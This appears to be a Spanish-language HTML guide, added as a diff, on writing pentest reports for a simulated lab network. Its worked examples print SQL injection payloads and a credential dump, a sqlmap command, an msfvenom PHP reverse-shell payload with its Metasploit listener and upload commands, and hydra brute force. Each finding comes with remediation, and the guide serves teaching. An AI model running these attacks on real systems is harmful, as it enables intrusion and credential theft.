@@ -1,0 +1,1000 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Guía de Informes de Auditoría - Pentest CFT Valparaíso 2026</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            line-height: 1.6;
+            color: #333;
+            background: #f4f4f4;
+        }
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            background: white;
+            box-shadow: 0 0 20px rgba(0,0,0,0.1);
+        }
+        header {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            padding: 40px;
+            text-align: center;
+        }
+        header h1 {
+            font-size: 2.5em;
+            margin-bottom: 10px;
+        }
+        header p {
+            font-size: 1.2em;
+            opacity: 0.9;
+        }
+        nav {
+            background: #2c3e50;
+            padding: 15px 40px;
+            position: sticky;
+            top: 0;
+            z-index: 100;
+        }
+        nav a {
+            color: white;
+            text-decoration: none;
+            margin-right: 25px;
+            font-weight: 500;
+            transition: color 0.3s;
+        }
+        nav a:hover {
+            color: #3498db;
+        }
+        .content {
+            padding: 40px;
+        }
+        .section {
+            margin-bottom: 50px;
+        }
+        .section h2 {
+            color: #667eea;
+            font-size: 2em;
+            margin-bottom: 20px;
+            padding-bottom: 10px;
+            border-bottom: 3px solid #667eea;
+        }
+        .section h3 {
+            color: #764ba2;
+            font-size: 1.5em;
+            margin-top: 30px;
+            margin-bottom: 15px;
+        }
+        .section h4 {
+            color: #2c3e50;
+            font-size: 1.2em;
+            margin-top: 20px;
+            margin-bottom: 10px;
+        }
+        .section p, .section li {
+            margin-bottom: 10px;
+            text-align: justify;
+        }
+        .section ul {
+            margin-left: 30px;
+            margin-bottom: 20px;
+        }
+        .highlight-box {
+            background: #f8f9fa;
+            border-left: 4px solid #667eea;
+            padding: 20px;
+            margin: 20px 0;
+            border-radius: 4px;
+        }
+        .warning-box {
+            background: #fff3cd;
+            border-left: 4px solid #ffc107;
+            padding: 20px;
+            margin: 20px 0;
+            border-radius: 4px;
+        }
+        .danger-box {
+            background: #f8d7da;
+            border-left: 4px solid #dc3545;
+            padding: 20px;
+            margin: 20px 0;
+            border-radius: 4px;
+        }
+        .success-box {
+            background: #d4edda;
+            border-left: 4px solid #28a745;
+            padding: 20px;
+            margin: 20px 0;
+            border-radius: 4px;
+        }
+        table {
+            width: 100%;
+            border-collapse: collapse;
+            margin: 20px 0;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.1);
+        }
+        th, td {
+            padding: 15px;
+            text-align: left;
+            border-bottom: 1px solid #ddd;
+        }
+        th {
+            background: #667eea;
+            color: white;
+            font-weight: 600;
+        }
+        tr:hover {
+            background: #f5f5f5;
+        }
+        .severity-critical {
+            color: #dc3545;
+            font-weight: bold;
+        }
+        .severity-high {
+            color: #fd7e14;
+            font-weight: bold;
+        }
+        .severity-medium {
+            color: #ffc107;
+            font-weight: bold;
+        }
+        .severity-low {
+            color: #28a745;
+            font-weight: bold;
+        }
+        code {
+            background: #f4f4f4;
+            padding: 2px 6px;
+            border-radius: 3px;
+            font-family: 'Courier New', monospace;
+            color: #e83e8c;
+        }
+        pre {
+            background: #2d2d2d;
+            color: #f8f8f2;
+            padding: 20px;
+            border-radius: 5px;
+            overflow-x: auto;
+            margin: 20px 0;
+        }
+        footer {
+            background: #2c3e50;
+            color: white;
+            text-align: center;
+            padding: 30px;
+            margin-top: 50px;
+        }
+        .template-example {
+            background: #e3f2fd;
+            border: 2px dashed #2196f3;
+            padding: 20px;
+            margin: 20px 0;
+            border-radius: 5px;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <header>
+            <h1>📋 Guía de Elaboración de Informes</h1>
+            <p>Auditoría de Seguridad - Infraestructura Empresarial Simulada</p>
+            <p>CFT Valparaíso 2026</p>
+        </header>
+
+        <nav>
+            <a href="#intro">Introducción</a>
+            <a href="#ejecutivo">Informe Ejecutivo</a>
+            <a href="#tecnico">Informe Técnico</a>
+            <a href="#ejemplos">Ejemplos</a>
+        </nav>
+
+        <div class="content">
+            <!-- INTRODUCCIÓN -->
+            <section id="intro" class="section">
+                <h2>📌 Introducción</h2>
+                <p>
+                    Un informe de auditoría de seguridad (pentest) debe comunicar los hallazgos de manera efectiva 
+                    a dos audiencias distintas: <strong>ejecutivos</strong> que toman decisiones estratégicas y de presupuesto, 
+                    y <strong>técnicos</strong> que implementarán las correcciones.
+                </p>
+
+                <div class="highlight-box">
+                    <h4>🎯 Objetivo de los informes</h4>
+                    <ul>
+                        <li><strong>Informe Ejecutivo:</strong> Presentar el riesgo del negocio, impacto potencial y recomendaciones de alto nivel</li>
+                        <li><strong>Informe Técnico:</strong> Documentar cada vulnerabilidad con evidencia reproducible y pasos de remediación detallados</li>
+                    </ul>
+                </div>
+
+                <div class="warning-box">
+                    <strong>⚠️ Importante:</strong> Un buen informe no solo lista problemas, sino que prioriza por riesgo real, 
+                    proporciona contexto y facilita la toma de decisiones informadas.
+                </div>
+            </section>
+
+            <!-- INFORME EJECUTIVO -->
+            <section id="ejecutivo" class="section">
+                <h2>👔 Informe Ejecutivo</h2>
+                
+                <p>
+                    Dirigido a: <strong>CEO, CIO, CISO, Gerentes de TI, Jefes de Área</strong><br>
+                    Extensión: <strong>2-4 páginas máximo</strong><br>
+                    Lenguaje: <strong>No técnico, enfocado en impacto al negocio</strong>
+                </p>
+
+                <h3>📝 Estructura del Informe Ejecutivo</h3>
+
+                <h4>1. Resumen Ejecutivo</h4>
+                <p>Párrafo inicial de 3-5 líneas que responda:</p>
+                <ul>
+                    <li>¿Qué se auditó? (Alcance)</li>
+                    <li>¿Cuándo se realizó?</li>
+                    <li>¿Cuál es el veredicto general? (Postura de seguridad)</li>
+                </ul>
+
+                <div class="template-example">
+                    <h4>📄 Ejemplo:</h4>
+                    <p>
+                        <em>"Entre el 3 y el 5 de junio de 2026, se realizó una auditoría de seguridad ofensiva (penetration testing) 
+                        sobre la infraestructura DMZ y red corporativa interna de la organización. Se identificaron 
+                        <strong>8 vulnerabilidades críticas</strong> que permitieron el acceso no autorizado a datos confidenciales, 
+                        incluyendo información de nómina y contratos. La postura de seguridad actual representa un 
+                        <strong>riesgo alto</strong> para la continuidad del negocio y el cumplimiento normativo."</em>
+                    </p>
+                </div>
+
+                <h4>2. Alcance de la Auditoría</h4>
+                <p>Definir claramente qué se evaluó y qué no:</p>
+                <ul>
+                    <li><strong>En alcance:</strong> Servidor web DMZ (DVWA), red corporativa interna, servicios MySQL, FTP, SSH y SMB</li>
+                    <li><strong>Fuera de alcance:</strong> Ingeniería social, seguridad física, aplicaciones móviles, servicios cloud externos</li>
+                    <li><strong>Metodología:</strong> OWASP Testing Guide v4, PTES (Penetration Testing Execution Standard)</li>
+                </ul>
+
+                <h4>3. Hallazgos Clave (Dashboard de Riesgo)</h4>
+                <p>Presentar las vulnerabilidades en forma visual y cuantificada:</p>
+
+                <table>
+                    <thead>
+                        <tr>
+                            <th>Severidad</th>
+                            <th>Cantidad</th>
+                            <th>Impacto al Negocio</th>
+                        </tr>
+                    </thead>
+                    <tbody>
+                        <tr>
+                            <td class="severity-critical">🔴 Crítica</td>
+                            <td>3</td>
+                            <td>Compromiso total del sistema, acceso a datos confidenciales</td>
+                        </tr>
+                        <tr>
+                            <td class="severity-high">🟠 Alta</td>
+                            <td>5</td>
+                            <td>Escalamiento de privilegios, movimiento lateral en la red</td>
+                        </tr>
+                        <tr>
+                            <td class="severity-medium">🟡 Media</td>
+                            <td>7</td>
+                            <td>Exposición de información sensible, configuración insegura</td>
+                        </tr>
+                        <tr>
+                            <td class="severity-low">🟢 Baja</td>
+                            <td>4</td>
+                            <td>Endurecimiento recomendado, mejores prácticas</td>
+                        </tr>
+                    </tbody>
+                </table>
+
+                <h4>4. Principales Vulnerabilidades (Top 3-5)</h4>
+                <p>Describir las vulnerabilidades más críticas en lenguaje de negocio:</p>
+
+                <div class="danger-box">
+                    <h4>🔴 CRÍTICO #1: Inyección SQL sin autenticación</h4>
+                    <p><strong>Impacto:</strong> Un atacante externo puede extraer la base de datos completa sin credenciales, 
+                    incluyendo contraseñas de usuarios administrativos.</p>
+                    <p><strong>Escenario de ataque:</strong> Un competidor o ciberdelincuente podría robar información 
+                    de clientes y venderla en la dark web, resultando en sanciones por GDPR/LPDA de hasta €20M o 4% 
+                    de la facturación anual.</p>
+                    <p><strong>Esfuerzo de explotación:</strong> Bajo (herramientas automatizadas disponibles públicamente)</p>
+                </div>
+
+                <div class="danger-box">
+                    <h4>🔴 CRÍTICO #2: Subida de archivos maliciosos (RCE)</h4>
+                    <p><strong>Impacto:</strong> Permite ejecutar código arbitrario en el servidor web, 
+                    obteniendo control total del sistema.</p>
+                    <p><strong>Escenario de ataque:</strong> Un atacante podría instalar ransomware, cifrar archivos 
+                    críticos y exigir rescate. Tiempo de inactividad estimado: 3-7 días. Costo promedio: $200,000 USD.</p>
+                    <p><strong>Esfuerzo de explotación:</strong> Muy bajo (exploit point-and-click)</p>
+                </div>
+
+                <div class="warning-box">
+                    <h4>🟠 ALTA #1: Credenciales por defecto en servicios internos</h4>
+                    <p><strong>Impacto:</strong> Acceso no autorizado a FTP, SSH y SMB con credenciales predecibles.</p>
+                    <p><strong>Escenario de ataque:</strong> Un empleado descontento o atacante que logre acceso 
+                    inicial puede moverse libremente por la red interna y acceder a nóminas, contratos y datos financieros.</p>
+                    <p><strong>Esfuerzo de explotación:</strong> Bajo (fuerza bruta con diccionarios)</p>
+                </div>
+
+                <h4>5. Recomendaciones Estratégicas</h4>
+                <p>Proporcionar acciones de alto nivel priorizadas:</p>
+
+                <div class="success-box">
+                    <h4>✅ Plan de Acción Recomendado</h4>
+                    <ol>
+                        <li><strong>Inmediato (24-48 horas):</strong>
+                            <ul>
+                                <li>Desactivar temporalmente el formulario de subida de archivos en DVWA</li>
+                                <li>Cambiar todas las credenciales por defecto en servicios internos</li>
+                                <li>Implementar reglas de firewall para restringir acceso a red corporativa</li>
+                            </ul>
+                        </li>
+                        <li><strong>Corto plazo (1-2 semanas):</strong>
+                            <ul>
+                                <li>Implementar validación de entrada y consultas parametrizadas (SQL injection)</li>
+                                <li>Configurar WAF (Web Application Firewall) con reglas OWASP Core Rule Set</li>
+                                <li>Habilitar autenticación multifactor en servicios administrativos</li>
+                            </ul>
+                        </li>
+                        <li><strong>Mediano plazo (1-3 meses):</strong>
+                            <ul>
+                                <li>Implementar segmentación de red con VLANs y políticas de Zero Trust</li>
+                                <li>Capacitar al equipo de desarrollo en OWASP Top 10 y Secure Coding</li>
+                                <li>Establecer programa de gestión de parches y vulnerabilidades</li>
+                            </ul>
+                        </li>
+                    </ol>
+                </div>
+
+                <h4>6. Inversión Estimada vs. Costo de Incidente</h4>
+                <table>
+                    <thead>
+                        <tr>
+                            <th>Concepto</th>
+                            <th>Costo Estimado</th>
+                        </tr>
+                    </thead>
+                    <tbody>
+                        <tr>
+                            <td>Remediación de vulnerabilidades críticas</td>
+                            <td>$15,000 - $25,000 USD</td>
+                        </tr>
+                        <tr>
+                            <td>Implementación de WAF</td>
+                            <td>$8,000 - $12,000 USD/año</td>
+                        </tr>
+                        <tr>
+                            <td>Capacitación de personal</td>
+                            <td>$3,000 - $5,000 USD</td>
+                        </tr>
+                        <tr style="background: #f8d7da;">
+                            <td><strong>Costo promedio de brecha de datos (2026)</strong></td>
+                            <td><strong>$4.45M USD</strong></td>
+                        </tr>
+                        <tr style="background: #d4edda;">
+                            <td><strong>ROI de remediación</strong></td>
+                            <td><strong>17,780%</strong></td>
+                        </tr>
+                    </tbody>
+                </table>
+
+                <h4>7. Conclusión</h4>
+                <p>
+                    La infraestructura evaluada presenta vulnerabilidades críticas que requieren atención inmediata. 
+                    Sin embargo, con las recomendaciones implementadas, la organización puede alcanzar una postura 
+                    de seguridad robusta en un plazo de 3 meses. Se recomienda una re-auditoría en 6 meses para 
+                    validar la efectividad de las correcciones.
+                </p>
+            </section>
+
+            <!-- INFORME TÉCNICO -->
+            <section id="tecnico" class="section">
+                <h2>🔧 Informe Técnico</h2>
+                
+                <p>
+                    Dirigido a: <strong>Administradores de sistemas, Desarrolladores, Equipo de Seguridad</strong><br>
+                    Extensión: <strong>15-50 páginas (según cantidad de hallazgos)</strong><br>
+                    Lenguaje: <strong>Técnico detallado con evidencia reproducible</strong>
+                </p>
+
+                <h3>📝 Estructura del Informe Técnico</h3>
+
+                <h4>1. Información del Proyecto</h4>
+                <ul>
+                    <li><strong>Cliente:</strong> CFT Valparaíso</li>
+                    <li><strong>Fecha de auditoría:</strong> 3-5 de junio de 2026</li>
+                    <li><strong>Auditor(es):</strong> [Nombre del estudiante/equipo]</li>
+                    <li><strong>Tipo de prueba:</strong> Black-box / Grey-box / White-box</li>
+                    <li><strong>Alcance IP:</strong> 10.50.10.0/24 (DMZ), 10.50.20.0/24 (Corporativa)</li>
+                </ul>
+
+                <h4>2. Metodología</h4>
+                <p>Describir el enfoque utilizado:</p>
+                <ul>
+                    <li><strong>Reconocimiento:</strong> Escaneo de puertos (Nmap), enumeración de servicios</li>
+                    <li><strong>Análisis de vulnerabilidades:</strong> Identificación de CVEs, configuraciones inseguras</li>
+                    <li><strong>Explotación:</strong> Prueba de concepto controlada (PoC)</li>
+                    <li><strong>Post-explotación:</strong> Escalamiento de privilegios, movimiento lateral</li>
+                    <li><strong>Documentación:</strong> Captura de pantallas, logs, evidencia reproducible</li>
+                </ul>
+
+                <h4>3. Resumen de Hallazgos</h4>
+                <table>
+                    <thead>
+                        <tr>
+                            <th>#</th>
+                            <th>Vulnerabilidad</th>
+                            <th>Host Afectado</th>
+                            <th>Severidad</th>
+                            <th>CVSS v3.1</th>
+                        </tr>
+                    </thead>
+                    <tbody>
+                        <tr>
+                            <td>1</td>
+                            <td>Inyección SQL (SQLi)</td>
+                            <td>10.50.10.10:80</td>
+                            <td class="severity-critical">Crítica</td>
+                            <td>9.8</td>
+                        </tr>
+                        <tr>
+                            <td>2</td>
+                            <td>Remote Code Execution (File Upload)</td>
+                            <td>10.50.10.10:80</td>
+                            <td class="severity-critical">Crítica</td>
+                            <td>9.6</td>
+                        </tr>
+                        <tr>
+                            <td>3</td>
+                            <td>Credenciales por defecto - FTP</td>
+                            <td>10.50.20.30:21</td>
+                            <td class="severity-high">Alta</td>
+                            <td>8.1</td>
+                        </tr>
+                        <tr>
+                            <td>4</td>
+                            <td>Credenciales por defecto - SSH</td>
+                            <td>10.50.20.40:22</td>
+                            <td class="severity-high">Alta</td>
+                            <td>8.1</td>
+                        </tr>
+                        <tr>
+                            <td>5</td>
+                            <td>SMB sin autenticación - share público</td>
+                            <td>10.50.20.50:445</td>
+                            <td class="severity-high">Alta</td>
+                            <td>7.5</td>
+                        </tr>
+                        <tr>
+                            <td>6</td>
+                            <td>MySQL root sin contraseña</td>
+                            <td>10.50.20.20:3306</td>
+                            <td class="severity-critical">Crítica</td>
+                            <td>9.1</td>
+                        </tr>
+                        <tr>
+                            <td>7</td>
+                            <td>Falta de segmentación de red</td>
+                            <td>Toda la red</td>
+                            <td class="severity-medium">Media</td>
+                            <td>6.5</td>
+                        </tr>
+                        <tr>
+                            <td>8</td>
+                            <td>Información sensible en archivos de texto</td>
+                            <td>10.50.20.50:445</td>
+                            <td class="severity-medium">Media</td>
+                            <td>5.3</td>
+                        </tr>
+                    </tbody>
+                </table>
+
+                <h4>4. Detalle de Vulnerabilidades</h4>
+                <p>Cada vulnerabilidad debe documentarse siguiendo esta plantilla:</p>
+
+                <div class="template-example">
+                    <h4>📋 PLANTILLA DE VULNERABILIDAD</h4>
+                    <hr style="margin: 15px 0;">
+                    
+                    <p><strong>ID:</strong> VULN-001</p>
+                    <p><strong>Título:</strong> Inyección SQL en módulo de autenticación</p>
+                    <p><strong>Severidad:</strong> <span class="severity-critical">Crítica</span></p>
+                    <p><strong>CVSS v3.1:</strong> 9.8 (AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H)</p>
+                    <p><strong>CWE:</strong> CWE-89 (SQL Injection)</p>
+                    <p><strong>Host afectado:</strong> 10.50.10.10 (empresa-web-publica)</p>
+                    <p><strong>Puerto/Servicio:</strong> 80/HTTP (DVWA)</p>
+                    
+                    <hr style="margin: 15px 0;">
+                    
+                    <h4>📄 Descripción</h4>
+                    <p>
+                        El módulo de SQL Injection de DVWA no valida ni sanitiza la entrada del parámetro <code>id</code>, 
+                        permitiendo a un atacante inyectar comandos SQL arbitrarios. Esto permite extraer información 
+                        confidencial de la base de datos, modificar registros o ejecutar comandos a nivel de sistema operativo 
+                        si los privilegios de MySQL lo permiten.
+                    </p>
+
+                    <h4>🔍 Evidencia y Reproducción</h4>
+                    <p><strong>Paso 1:</strong> Acceder al módulo vulnerable</p>
+                    <pre>URL: http://10.50.10.10/vulnerabilities/sqli/</pre>
+                    
+                    <p><strong>Paso 2:</strong> Inyectar payload básico para confirmar vulnerabilidad</p>
+                    <pre>Payload: ' OR '1'='1
+Resultado: Se muestran todos los registros de la tabla users</pre>
+                    
+                    <p><strong>Paso 3:</strong> Extraer información de la base de datos</p>
+                    <pre>Payload: 1' UNION SELECT null, database()-- -
+Resultado: dvwa</pre>
+                    
+                    <p><strong>Paso 4:</strong> Enumerar tablas</p>
+                    <pre>Payload: 1' UNION SELECT null, table_name FROM information_schema.tables WHERE table_schema=database()-- -
+Resultado: users, guestbook</pre>
+                    
+                    <p><strong>Paso 5:</strong> Volcar credenciales</p>
+                    <pre>Payload: 1' UNION SELECT user, password FROM users-- -
+Resultado:
+admin | 5f4dcc3b5aa765d61d8327deb882cf99
+gordonb | e99a18c428cb38d5f260853678922e03
+pablo | 0d107d09f5bbe40cade3de5c71e9e9b7</pre>
+                    
+                    <p><strong>Automatización con SQLMap:</strong></p>
+                    <pre>sqlmap -u "http://10.50.10.10/vulnerabilities/sqli/?id=1&Submit=Submit" \
+  --cookie="PHPSESSID=abc123; security=low" \
+  -D dvwa -T users --dump --batch
+
+[INFO] retrieved: admin:5f4dcc3b5aa765d61d8327deb882cf99
+[INFO] cracking hash with rockyou.txt
+[SUCCESS] admin:password</pre>
+                    
+                    <h4>💥 Impacto Técnico</h4>
+                    <ul>
+                        <li>Extracción completa de la base de datos (confidencialidad)</li>
+                        <li>Modificación o eliminación de registros (integridad)</li>
+                        <li>Potencial denegación de servicio mediante DROP TABLE (disponibilidad)</li>
+                        <li>Posible ejecución de comandos del sistema si MySQL corre con privilegios elevados</li>
+                    </ul>
+                    
+                    <h4>🛠️ Remediación</h4>
+                    <ol>
+                        <li><strong>Inmediata (workaround):</strong> Desactivar el módulo vulnerable o restringir acceso mediante IP whitelisting</li>
+                        <li><strong>Solución permanente:</strong> Implementar consultas parametrizadas (prepared statements):
+<pre>// Código vulnerable:
+$query = "SELECT * FROM users WHERE user_id = '$id'";
+
+// Código seguro con PDO:
+$stmt = $pdo->prepare("SELECT * FROM users WHERE user_id = ?");
+$stmt->execute([$id]);</pre>
+                        </li>
+                        <li>Implementar validación de entrada (whitelist de caracteres permitidos)</li>
+                        <li>Aplicar principio de mínimo privilegio en usuario de base de datos (no usar root)</li>
+                        <li>Implementar WAF con reglas anti-SQLi (ModSecurity con OWASP CRS)</li>
+                    </ol>
+                    
+                    <h4>📚 Referencias</h4>
+                    <ul>
+                        <li><a href="https://owasp.org/www-community/attacks/SQL_Injection">OWASP SQL Injection</a></li>
+                        <li><a href="https://cwe.mitre.org/data/definitions/89.html">CWE-89: SQL Injection</a></li>
+                        <li><a href="https://cheatsheetseries.owasp.org/cheatsheets/SQL_Injection_Prevention_Cheat_Sheet.html">OWASP SQL Injection Prevention Cheat Sheet</a></li>
+                    </ul>
+                </div>
+
+                <hr style="margin: 30px 0;">
+
+                <div class="template-example">
+                    <h4>📋 EJEMPLO 2: Remote Code Execution via File Upload</h4>
+                    <hr style="margin: 15px 0;">
+                    
+                    <p><strong>ID:</strong> VULN-002</p>
+                    <p><strong>Título:</strong> Ejecución remota de código mediante subida de archivos sin validación</p>
+                    <p><strong>Severidad:</strong> <span class="severity-critical">Crítica</span></p>
+                    <p><strong>CVSS v3.1:</strong> 9.6 (AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H)</p>
+                    <p><strong>CWE:</strong> CWE-434 (Unrestricted Upload of File with Dangerous Type)</p>
+                    <p><strong>Host afectado:</strong> 10.50.10.10</p>
+                    
+                    <hr style="margin: 15px 0;">
+                    
+                    <h4>📄 Descripción</h4>
+                    <p>
+                        El módulo de File Upload no valida la extensión ni el tipo MIME de los archivos subidos, 
+                        permitiendo la carga de scripts PHP maliciosos que se ejecutan en el contexto del servidor web. 
+                        Esto otorga al atacante control total sobre el sistema.
+                    </p>
+                    
+                    <h4>🔍 Evidencia y Reproducción</h4>
+                    
+                    <p><strong>Paso 1:</strong> Generar payload con msfvenom</p>
+                    <pre>msfvenom -p php/meterpreter/reverse_tcp \
+  LHOST=10.50.10.99 \
+  LPORT=4444 \
+  -f raw \
+  -o shell.php</pre>
+                    
+                    <p><strong>Paso 2:</strong> Configurar listener en Metasploit</p>
+                    <pre>msfconsole -q
+use exploit/multi/handler
+set payload php/meterpreter/reverse_tcp
+set LHOST 10.50.10.99
+set LPORT 4444
+exploit -j</pre>
+                    
+                    <p><strong>Paso 3:</strong> Subir archivo malicioso</p>
+                    <pre>curl -b "PHPSESSID=abc123; security=low" \
+  -F "uploaded=@shell.php" \
+  -F "Upload=Upload" \
+  http://10.50.10.10/vulnerabilities/upload/
+
+Response: ../../hackable/uploads/shell.php succesfully uploaded!</pre>
+                    
+                    <p><strong>Paso 4:</strong> Activar el payload</p>
+                    <pre>curl http://10.50.10.10/hackable/uploads/shell.php
+
+[Metasploit output]
+[*] Sending stage (39927 bytes) to 10.50.10.10
+[*] Meterpreter session 1 opened</pre>
+                    
+                    <p><strong>Paso 5:</strong> Post-explotación</p>
+                    <pre>meterpreter > sysinfo
+Computer    : empresa-web-publica
+OS          : Linux 5.15.0-debian
+Meterpreter : php/linux
+
+meterpreter > getuid
+Server username: www-data
+
+meterpreter > ifconfig
+eth0: 10.50.10.10
+eth1: 10.50.20.10  ← Punto de pivote hacia red corporativa</pre>
+                    
+                    <h4>💥 Impacto Técnico</h4>
+                    <ul>
+                        <li>Control total del servidor web (RCE)</li>
+                        <li>Acceso al sistema de archivos del servidor</li>
+                        <li>Posibilidad de instalar backdoors persistentes</li>
+                        <li>Punto de pivote para atacar la red corporativa interna (10.50.20.0/24)</li>
+                        <li>Robo de credenciales almacenadas en archivos de configuración</li>
+                        <li>Instalación de malware, ransomware o cryptominers</li>
+                    </ul>
+                    
+                    <h4>🛠️ Remediación</h4>
+                    <ol>
+                        <li><strong>Validación de extensión:</strong> Whitelist de extensiones permitidas (jpg, png, pdf)</li>
+                        <li><strong>Validación de tipo MIME real:</strong> Usar funciones como <code>finfo_file()</code> en PHP</li>
+                        <li><strong>Renombrar archivos:</strong> Generar nombre aleatorio y eliminar extensión original</li>
+                        <li><strong>Almacenar fuera del webroot:</strong> Guardar uploads en directorio no accesible por HTTP</li>
+                        <li><strong>Deshabilitar ejecución:</strong> Configurar Apache/Nginx para no ejecutar scripts en directorio de uploads</li>
+                    </ol>
+                    
+                    <p><strong>Ejemplo de configuración Apache (.htaccess en /uploads):</strong></p>
+                    <pre>php_flag engine off
+AddType text/plain .php .php3 .phtml .pht</pre>
+                    
+                    <p><strong>Código PHP seguro:</strong></p>
+                    <pre>$allowed_ext = ['jpg', 'jpeg', 'png', 'pdf'];
+$file_ext = strtolower(pathinfo($_FILES['file']['name'], PATHINFO_EXTENSION));
+
+if (!in_array($file_ext, $allowed_ext)) {
+    die("Extensión no permitida");
+}
+
+// Validar tipo MIME real
+$finfo = finfo_open(FILEINFO_MIME_TYPE);
+$mime = finfo_file($finfo, $_FILES['file']['tmp_name']);
+finfo_close($finfo);
+
+$allowed_mime = ['image/jpeg', 'image/png', 'application/pdf'];
+if (!in_array($mime, $allowed_mime)) {
+    die("Tipo de archivo no permitido");
+}
+
+// Generar nombre aleatorio
+$new_name = bin2hex(random_bytes(16)) . '.' . $file_ext;
+move_uploaded_file($_FILES['file']['tmp_name'], '/var/uploads/' . $new_name);</pre>
+                </div>
+
+                <hr style="margin: 30px 0;">
+
+                <div class="template-example">
+                    <h4>📋 EJEMPLO 3: Credenciales por Defecto - FTP</h4>
+                    <hr style="margin: 15px 0;">
+                    
+                    <p><strong>ID:</strong> VULN-003</p>
+                    <p><strong>Título:</strong> Credenciales por defecto en servicio FTP</p>
+                    <p><strong>Severidad:</strong> <span class="severity-high">Alta</span></p>
+                    <p><strong>CVSS v3.1:</strong> 8.1 (AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N)</p>
+                    <p><strong>CWE:</strong> CWE-798 (Use of Hard-coded Credentials)</p>
+                    <p><strong>Host afectado:</strong> 10.50.20.30</p>
+                    
+                    <hr style="margin: 15px 0;">
+                    
+                    <h4>📄 Descripción</h4>
+                    <p>
+                        El servidor FTP utiliza credenciales predeterminadas ampliamente conocidas (msfadmin/msfadmin), 
+                        permitiendo acceso no autorizado a archivos corporativos. Estas credenciales son trivialmente 
+                        descubiertas mediante diccionarios de contraseñas comunes.
+                    </p>
+                    
+                    <h4>🔍 Evidencia y Reproducción</h4>
+                    
+                    <p><strong>Enumeración del servicio:</strong></p>
+                    <pre>proxychains4 nmap -sT -Pn -sV 10.50.20.30 -p21
+
+PORT   STATE SERVICE VERSION
+21/tcp open  ftp     vsftpd 2.3.4</pre>
+                    
+                    <p><strong>Ataque de fuerza bruta (Hydra):</strong></p>
+                    <pre>proxychains4 hydra -L users.txt -P passwords.txt ftp://10.50.20.30
+
+[21][ftp] host: 10.50.20.30   login: msfadmin   password: msfadmin
+[STATUS] attack finished for 10.50.20.30 (valid pair found)</pre>
+                    
+                    <p><strong>Acceso manual:</strong></p>
+                    <pre>proxychains4 ftp 10.50.20.30
+Name: msfadmin
+Password: msfadmin
+
+ftp> ls
+drwxr-xr-x    3 1000     1000         4096 Jun 03 10:23 reportes
+-rw-r--r--    1 1000     1000           48 Jun 03 10:20 FLAG.txt
+
+ftp> get FLAG.txt
+226 Transfer complete
+
+ftp> get reportes/reporte_mensual.txt
+226 Transfer complete</pre>
+                    
+                    <p><strong>Contenido de FLAG.txt:</strong></p>
+                    <pre>FLAG{ftp_insecure_default_credentials_2026}</pre>
+                    
+                    <h4>💥 Impacto Técnico</h4>
+                    <ul>
+                        <li>Acceso no autorizado a reportes corporativos</li>
+                        <li>Filtración de información sensible (nóminas, contratos, reportes financieros)</li>
+                        <li>Posible modificación o eliminación de archivos críticos</li>
+                        <li>Uso del servidor FTP como vector de distribución de malware interno</li>
+                    </ul>
+                    
+                    <h4>🛠️ Remediación</h4>
+                    <ol>
+                        <li><strong>Cambiar credenciales inmediatamente</strong> con contraseña fuerte (mínimo 16 caracteres, alfanumérico + símbolos)</li>
+                        <li><strong>Implementar autenticación basada en claves SSH</strong> (SFTP en lugar de FTP)</li>
+                        <li><strong>Deshabilitar FTP</strong> y migrar a protocolos seguros (SFTP, FTPS)</li>
+                        <li><strong>Implementar fail2ban</strong> para bloquear intentos de fuerza bruta</li>
+                        <li><strong>Auditoría de logs:</strong> Revisar <code>/var/log/vsftpd.log</code> para detectar accesos no autorizados previos</li>
+                    </ol>
+                    
+                    <p><strong>Ejemplo de configuración segura (vsftpd.conf):</strong></p>
+                    <pre>anonymous_enable=NO
+local_enable=YES
+write_enable=NO
+chroot_local_user=YES
+ssl_enable=YES
+rsa_cert_file=/etc/ssl/certs/vsftpd.pem
+rsa_private_key_file=/etc/ssl/private/vsftpd.key
+force_local_data_ssl=YES
+force_local_logins_ssl=YES</pre>
+                </div>
+
+                <h4>5. Cadena de Ataque Completa (Kill Chain)</h4>
+                <p>Documentar el flujo de compromiso de principio a fin:</p>
+
+                <div class="highlight-box">
+                    <h4>🎯 Escenario: De Internet a Red Corporativa</h4>
+                    <ol>
+                        <li><strong>Reconocimiento:</strong> Escaneo de puertos descubre servidor web en 10.50.10.10</li>
+                        <li><strong>Identificación:</strong> Fingerprinting revela DVWA v1.10</li>
+                        <li><strong>Explotación inicial:</strong> SQLi en módulo de autenticación → extracción de credenciales admin</li>
+                        <li><strong>Escalamiento:</strong> File upload vulnerable → shell PHP → sesión Meterpreter</li>
+                        <li><strong>Pivoting:</strong> Descubrimiento de segunda interfaz (10.50.20.10) → configuración de SOCKS proxy</li>
+                        <li><strong>Reconocimiento interno:</strong> Escaneo de red corporativa vía proxychains</li>
+                        <li><strong>Movimiento lateral:</strong> Credenciales por defecto en FTP/SSH/SMB → acceso a múltiples sistemas</li>
+                        <li><strong>Objetivo alcanzado:</strong> Acceso a base de datos MySQL con usuario root sin contraseña</li>
+                        <li><strong>Exfiltración:</strong> Descarga de archivos confidenciales (nóminas, contratos, accesos_sistemas.txt)</li>
+                    </ol>
+                </div>
+
+                <h4>6. Anexos Técnicos</h4>
+                <ul>
+                    <li><strong>Anexo A:</strong> Salida completa de escaneos Nmap</li>
+                    <li><strong>Anexo B:</strong> Logs de SQLMap</li>
+                    <li><strong>Anexo C:</strong> Scripts de explotación personalizados</li>
+                    <li><strong>Anexo D:</strong> Capturas de pantalla adicionales</li>
+                    <li><strong>Anexo E:</strong> Hashes MD5 extraídos y crackeados</li>
+                </ul>
+            </section>
+
+            <!-- EJEMPLOS ADICIONALES -->
+            <section id="ejemplos" class="section">
+                <h2>📚 Ejemplos de Buenas Prácticas</h2>
+
+                <h3>✅ Qué SÍ hacer en un informe</h3>
+                <ul>
+                    <li>Incluir capturas de pantalla con timestamps y watermarks del auditor</li>
